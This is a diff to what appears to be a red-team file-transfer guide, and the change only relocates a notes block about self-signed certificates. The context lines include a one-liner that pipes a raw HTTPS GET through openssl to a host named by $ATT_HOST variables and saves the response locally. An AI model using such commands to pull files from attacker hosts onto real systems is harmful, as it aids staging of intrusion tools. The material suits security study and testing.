@@ -287,6 +287,10 @@ tmp_dl_file=$(find /tmp -type f -name "$RFILE" 2>/dev/null | grep '/tmp/tmp\.' |
 
 TESTED ON: Kali 2023.2
 
+**NOTES**:
+  * works with self-signed X.509 certificates
+  * upon download, an error will appear in stdout, which can be ignored (i.e. file successfully downloaded)
+
 ### (HTTPS)
 
 **1. [CLIENT] open terminal session**
@@ -307,10 +311,6 @@ export RFILE=testfile_200MB;
 ```
 echo -e "GET $ATT_PATH$RFILE HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" | openssl s_client -quiet -connect $ATT_HOST:$ATT_PORT | tail -n +8 > $PWD/$RFILE; md5sum $PWD/$RFILE;
 ```
-
-**NOTES**:
-  * works with self-signed X.509 certificates
-  * upon download, an error will appear in stdout, which can be ignored (i.e. file successfully downloaded)
 
 <p align="center">
   <kbd>
